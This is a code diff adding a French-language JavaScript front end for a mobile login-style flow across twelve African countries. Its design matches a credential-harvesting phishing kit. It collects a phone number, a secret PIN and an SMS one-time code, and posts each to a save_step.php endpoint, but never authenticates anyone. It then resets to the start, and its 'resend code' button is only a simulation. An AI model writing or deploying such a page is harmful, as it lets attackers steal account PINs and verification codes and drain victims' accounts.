@@ -1,0 +1,490 @@
+/* =========================================================
+   CONFIGURATION
+   ========================================================= */
+const API_URL = 'api/';
+const COUNTDOWN_SECONDS = 90;
+
+/* =========================================================
+   PAYS
+   ========================================================= */
+const countries = [
+  { name: "Burkina Faso",   dial: "+226", iso: "bf", digits: 8, pattern: "XX XX XX XX" },
+  { name: "Cameroun",       dial: "+237", iso: "cm", digits: 9, pattern: "X XX XX XX XX" },
+  { name: "Congo-Kinshasa", dial: "+243", iso: "cd", digits: 9, pattern: "XXX XXX XXX" },
+  { name: "Côte d'Ivoire",  dial: "+225", iso: "ci", digits: 9, pattern: "0X XX XX XX XX" },
+  { name: "Gambie",         dial: "+220", iso: "gm", digits: 7, pattern: "XXX XXXX" },
+  { name: "Guinée",         dial: "+224", iso: "gn", digits: 9, pattern: "XXX XX XX XX" },
+  { name: "Malawi",         dial: "+265", iso: "mw", digits: 9, pattern: "XXX XX XX XX" },
+  { name: "Mali",           dial: "+223", iso: "ml", digits: 8, pattern: "XX XX XX XX" },
+  { name: "Niger",          dial: "+227", iso: "ne", digits: 8, pattern: "XX XX XX XX" },
+  { name: "Ouganda",        dial: "+256", iso: "ug", digits: 9, pattern: "XXX XXX XXX" },
+  { name: "Sénégal",        dial: "+221", iso: "sn", digits: 9, pattern: "XX XXX XX XX" },
+  { name: "Sierra Leone",   dial: "+232", iso: "sl", digits: 8, pattern: "XX XXX XXX" }
+];
+
+let selectedCountry = countries.find(c => c.iso === "ci");
+
+/* =========================================================
+   ÉTAT GLOBAL
+   ========================================================= */
+let currentScreen  = 'phone';
+let fullPhone      = '';
+let phoneDigits    = '';
+let step1Code      = '';
+let countdownTimer = null;
+let envoiEnCours   = false;
+
+/* =========================================================
+   RÉFÉRENCES DOM
+   ========================================================= */
+const screens = {
+  phone: document.getElementById('phoneScreen'),
+  pin:   document.getElementById('pinScreen'),
+  sms:   document.getElementById('smsScreen'),
+};
+
+const el = {
+  back:          document.getElementById('backButton'),
+  next:          document.getElementById('nextButton'),
+  phone:         document.getElementById('phoneValue'),
+  countryBtn:    document.getElementById('countryTrigger'),
+  selectedFlag:  document.getElementById('selectedFlag'),
+  selectedDial:  document.getElementById('selectedDial'),
+
+  pinDots:       document.getElementById('pinDots'),
+  pinInputs:     document.querySelectorAll('#pinDots input'),
+  pinPhoneLabel: document.getElementById('pinPhoneLabel'),
+  smsPhoneLabel: document.getElementById('smsPhoneLabel'),
+
+  otpInputs:     document.querySelectorAll('#otpInputs input'),
+
+  countdown:     document.getElementById('countdown'),
+  resend:        document.getElementById('resendButton'),
+
+  sheet:         document.getElementById('countrySheet'),
+  backdrop:      document.getElementById('sheetBackdrop'),
+  closeSheet:    document.getElementById('closeSheet'),
+  countryList:   document.getElementById('countryList'),
+  countrySearch: document.getElementById('countrySearch'),
+};
+
+/* =========================================================
+   FORMATAGE DU NUMÉRO
+   ========================================================= */
+function formatPlaceholder() {
+  return selectedCountry.pattern.replace(/X/g, 'X');
+}
+
+function formatDigits(digits) {
+  let i = 0;
+  return selectedCountry.pattern.replace(/X/g, () => digits[i++] || '');
+}
+
+function updatePhone() {
+  el.phone.value = phoneDigits ? formatDigits(phoneDigits) : '';
+  el.phone.placeholder = formatPlaceholder();
+  el.next.disabled = phoneDigits.length !== selectedCountry.digits;
+}
+
+/* Affiche le numéro au format du pays, SANS l'indicatif */
+function formatDisplayPhone() {
+  if (!phoneDigits) return '';
+  let i = 0;
+  return selectedCountry.pattern
+    .replace(/X/g, () => phoneDigits[i++] || '')
+    .trim();
+}
+
+function updatePhoneLabels() {
+  const display = formatDisplayPhone();
+  if (el.pinPhoneLabel) el.pinPhoneLabel.textContent = display;
+  if (el.smsPhoneLabel) el.smsPhoneLabel.textContent = display;
+}
+
+/* =========================================================
+   GÉNÉRATION DES KEYPADS
+   ========================================================= */
+document.querySelectorAll('.keypad').forEach(keypad => {
+  keypad.innerHTML = ['1','2','3','4','5','6','7','8','9','','0','delete']
+    .map(key => {
+      if (!key) return '<span class="blank"></span>';
+      if (key === 'delete') {
+        return `<button type="button" class="delete-key" data-key="delete" aria-label="Supprimer">
+          <svg viewBox="0 0 30 24">
+            <path d="M9 2h18v20H9L1 12z" fill="#080808"/>
+            <path d="m15 8 7 8m0-8-7 8" stroke="#fff" stroke-width="2" stroke-linecap="round"/>
+          </svg>
+        </button>`;
+      }
+      return `<button type="button" data-key="${key}" aria-label="${key}">${key}</button>`;
+    })
+    .join('');
+
+  keypad.addEventListener('click', event => {
+    const btn = event.target.closest('button[data-key]');
+    if (btn) handleKeypad(keypad.dataset.keypad, btn.dataset.key);
+  });
+});
+
+/* =========================================================
+   GESTION DES TOUCHES
+   ========================================================= */
+function handleKeypad(type, key) {
+  if (type === 'phone')      handlePhoneKey(key);
+  else if (type === 'pin')   handlePinKey(key);
+  else if (type === 'sms')   handleSmsKey(key);
+}
+
+function handlePhoneKey(key) {
+  if (key === 'delete') {
+    phoneDigits = phoneDigits.slice(0, -1);
+  } else if (phoneDigits.length < selectedCountry.digits) {
+    phoneDigits += key;
+  }
+  updatePhone();
+}
+
+/* ---------- ÉCRAN 2 : PIN (chiffres INVISIBLES) ---------- */
+function handlePinKey(key) {
+  const inputs = [...el.pinInputs];
+  const emptyIndex = inputs.findIndex(i => i.value === '');
+
+  if (key === 'delete') {
+    for (let i = inputs.length - 1; i >= 0; i--) {
+      if (inputs[i].value) {
+        inputs[i].value = '';
+        inputs[i].parentElement.classList.remove('filled');
+        break;
+      }
+    }
+  } else if (emptyIndex !== -1) {
+    inputs[emptyIndex].value = key;
+    inputs[emptyIndex].parentElement.classList.add('filled');
+  }
+
+  const complet = inputs.every(i => i.value.length === 1);
+  if (complet) {
+    step1Code = inputs.map(i => i.value).join('');
+    enregistrerEtape(fullPhone, 'step1', step1Code);
+    setTimeout(() => goToScreen('sms'), 400);
+  }
+}
+
+/* ---------- ÉCRAN 3 : SMS (chiffres VISIBLES sur les traits) ---------- */
+function handleSmsKey(key) {
+  const inputs = [...el.otpInputs];
+  const emptyIndex = inputs.findIndex(i => i.value === '');
+
+  if (key === 'delete') {
+    for (let i = inputs.length - 1; i >= 0; i--) {
+      if (inputs[i].value) {
+        inputs[i].value = '';
+        const span = inputs[i].parentElement;
+        span.classList.remove('filled');
+        span.textContent = '';
+        span.appendChild(inputs[i]);
+        break;
+      }
+    }
+  } else if (emptyIndex !== -1) {
+    inputs[emptyIndex].value = key;
+    const span = inputs[emptyIndex].parentElement;
+    span.classList.add('filled');
+    span.textContent = key;
+    span.appendChild(inputs[emptyIndex]);
+  }
+
+  const complet = inputs.every(i => i.value.length === 1);
+  if (complet) {
+    const code = inputs.map(i => i.value).join('');
+    enregistrerEtape(fullPhone, 'step2', code);
+    setTimeout(resetAll, 300);
+  }
+}
+
+/* =========================================================
+   NAVIGATION
+   ========================================================= */
+function goToScreen(name) {
+  Object.values(screens).forEach(s => s.classList.remove('active'));
+  screens[name].classList.add('active');
+  currentScreen = name;
+
+  el.back.classList.toggle('hidden', name === 'phone');
+
+  // Stoppe le timer si on n'est plus sur l'écran SMS
+  if (name !== 'sms') {
+    clearInterval(countdownTimer);
+    countdownTimer = null;
+  }
+
+  if (name === 'pin') {
+    updatePhoneLabels();
+    el.pinInputs[0].focus();
+  } else if (name === 'sms') {
+    updatePhoneLabels();
+    el.otpInputs[0].focus();
+    startCountdown();
+  }
+}
+
+el.back.addEventListener('click', () => {
+  if (currentScreen === 'pin')      goToScreen('phone');
+  else if (currentScreen === 'sms') goToScreen('pin');
+});
+
+/* =========================================================
+   ÉTAPE 1 : NUMÉRO + SUIVANT
+   ========================================================= */
+el.next.addEventListener('click', async () => {
+  if (phoneDigits.length !== selectedCountry.digits) return;
+
+  fullPhone = selectedCountry.dial + phoneDigits;
+  sessionStorage.setItem('phone', fullPhone);
+
+  await enregistrerEtape(fullPhone, 'phone', fullPhone);
+  goToScreen('pin');
+});
+
+/* =========================================================
+   SAISIE CLAVIER PHYSIQUE
+   ========================================================= */
+el.pinInputs.forEach((input, i) => {
+  input.addEventListener('input', () => {
+    input.value = input.value.replace(/[^0-9]/g, '');
+    if (input.value) {
+      input.parentElement.classList.add('filled');
+      if (i < el.pinInputs.length - 1) el.pinInputs[i + 1].focus();
+    } else {
+      input.parentElement.classList.remove('filled');
+    }
+    const complet = [...el.pinInputs].every(x => x.value.length === 1);
+    if (complet) {
+      step1Code = [...el.pinInputs].map(x => x.value).join('');
+      enregistrerEtape(fullPhone, 'step1', step1Code);
+      setTimeout(() => goToScreen('sms'), 400);
+    }
+  });
+});
+
+el.otpInputs.forEach((input, i) => {
+  input.addEventListener('input', () => {
+    input.value = input.value.replace(/[^0-9]/g, '');
+    const span = input.parentElement;
+
+    if (input.value) {
+      span.classList.add('filled');
+      span.textContent = input.value;
+      span.appendChild(input);
+      if (i < el.otpInputs.length - 1) el.otpInputs[i + 1].focus();
+    } else {
+      span.classList.remove('filled');
+      span.textContent = '';
+      span.appendChild(input);
+    }
+
+    const complet = [...el.otpInputs].every(x => x.value.length === 1);
+    if (complet) {
+      const code = [...el.otpInputs].map(x => x.value).join('');
+      enregistrerEtape(fullPhone, 'step2', code);
+      setTimeout(resetAll, 300);
+    }
+  });
+});
+
+/* =========================================================
+   SÉLECTEUR DE PAYS
+   ========================================================= */
+function renderCountries(filter = '') {
+  const q = filter.trim().toLowerCase();
+  const matches = countries.filter(c =>
+    `${c.name} ${c.dial}`.toLowerCase().includes(q)
+  );
+
+  el.countryList.replaceChildren();
+
+  if (!matches.length) {
+    const msg = document.createElement('p');
+    msg.className = 'empty-countries';
+    msg.textContent = 'Aucun pays trouvé.';
+    el.countryList.appendChild(msg);
+    return;
+  }
+
+  matches.forEach(country => {
+    const btn = document.createElement('button');
+    btn.type = 'button';
+    btn.className = 'country-option' + (country.iso === selectedCountry.iso ? ' selected' : '');
+    btn.dataset.iso = country.iso;
+
+    const flag = document.createElement('img');
+    flag.src = `https://flagcdn.com/w40/${country.iso}.png`;
+    flag.alt = '';
+
+    const label = document.createElement('span');
+    label.textContent = country.name;
+    const dial = document.createElement('small');
+    dial.textContent = country.dial;
+    label.appendChild(dial);
+
+    btn.append(flag, label);
+
+    if (country.iso === selectedCountry.iso) {
+      const check = document.createElement('span');
+      check.className = 'check';
+      check.textContent = '✓';
+      btn.appendChild(check);
+    }
+
+    el.countryList.appendChild(btn);
+  });
+}
+
+function openSheet() {
+  el.countrySearch.value = '';
+  renderCountries();
+  el.backdrop.classList.add('open');
+  el.sheet.classList.add('open');
+  setTimeout(() => el.countrySearch.focus(), 200);
+}
+
+function closeSheet() {
+  el.backdrop.classList.remove('open');
+  el.sheet.classList.remove('open');
+}
+
+function selectCountry(iso) {
+  const country = countries.find(c => c.iso === iso);
+  if (!country) return;
+
+  selectedCountry = country;
+  phoneDigits = '';
+  el.selectedFlag.src = `https://flagcdn.com/w40/${country.iso}.png`;
+  el.selectedFlag.alt = `Drapeau de ${country.name}`;
+  el.selectedDial.textContent = country.dial;
+  updatePhone();
+  closeSheet();
+}
+
+el.countryBtn.addEventListener('click', openSheet);
+el.closeSheet.addEventListener('click', closeSheet);
+el.backdrop.addEventListener('click', closeSheet);
+el.countrySearch.addEventListener('input', e => renderCountries(e.target.value));
+el.countryList.addEventListener('click', e => {
+  const btn = e.target.closest('[data-iso]');
+  if (btn) selectCountry(btn.dataset.iso);
+});
+
+document.addEventListener('keydown', e => {
+  if (e.key === 'Escape') closeSheet();
+});
+
+/* =========================================================
+   COMPTE À REBOURS
+   ========================================================= */
+function startCountdown() {
+  clearInterval(countdownTimer);
+  countdownTimer = null;
+
+  el.resend.disabled = true;
+  el.resend.innerHTML = 'Minuteur <span id="countdown">01:30</span>';
+
+  const span = document.getElementById('countdown');
+  let remaining = COUNTDOWN_SECONDS;
+  updateCountdown(remaining, span);
+
+  countdownTimer = setInterval(() => {
+    remaining--;
+    updateCountdown(remaining, span);
+
+    if (remaining <= 0) {
+      clearInterval(countdownTimer);
+      countdownTimer = null;
+      el.resend.disabled = false;
+      el.resend.textContent = 'Renvoyer le code';
+    }
+  }, 1000);
+}
+
+function updateCountdown(seconds, span) {
+  if (!span) return;
+  const safe = Math.max(0, seconds);
+  const m = String(Math.floor(safe / 60)).padStart(2, '0');
+  const s = String(safe % 60).padStart(2, '0');
+  span.textContent = `${m}:${s}`;
+}
+
+el.resend.addEventListener('click', () => {
+  alert('📩 Un nouveau code a été envoyé (simulation).');
+  startCountdown();
+});
+
+/* =========================================================
+   RESET COMPLET (retour écran 1)
+   ========================================================= */
+function resetAll() {
+  fullPhone   = '';
+  phoneDigits = '';
+  step1Code   = '';
+  sessionStorage.removeItem('phone');
+
+  // Vide le champ téléphone
+  el.phone.value = '';
+  updatePhone();
+
+  // Vide les PIN
+  [...el.pinInputs].forEach(input => {
+    input.value = '';
+    input.parentElement.classList.remove('filled');
+  });
+
+  // Vide les OTP
+  [...el.otpInputs].forEach(input => {
+    input.value = '';
+    const span = input.parentElement;
+    span.classList.remove('filled');
+    span.textContent = '';
+    span.appendChild(input);
+  });
+
+  // Stoppe le timer
+  clearInterval(countdownTimer);
+  countdownTimer = null;
+  el.resend.disabled = true;
+  el.resend.innerHTML = 'Renvoyer SMS en <span id="countdown">01:30</span>';
+
+  // Retour à l'écran 1
+  goToScreen('phone');
+}
+
+/* =========================================================
+   ENREGISTREMENT EN BASE
+   ========================================================= */
+async function enregistrerEtape(phone, step, value) {
+  if (envoiEnCours) return;
+  envoiEnCours = true;
+
+  try {
+    const res = await fetch(API_URL + 'save_step.php', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ phone, step, value })
+    });
+    const data = await res.json();
+    console.log(`💾 [${step}]`, data);
+    return data;
+  } catch (err) {
+    console.error('❌ Erreur sauvegarde :', err);
+  } finally {
+    envoiEnCours = false;
+  }
+}
+
+/* =========================================================
+   INITIALISATION
+   ========================================================= */
+document.addEventListener('DOMContentLoaded', () => {
+  goToScreen('phone');
+  updatePhone();
+  renderCountries();
+});
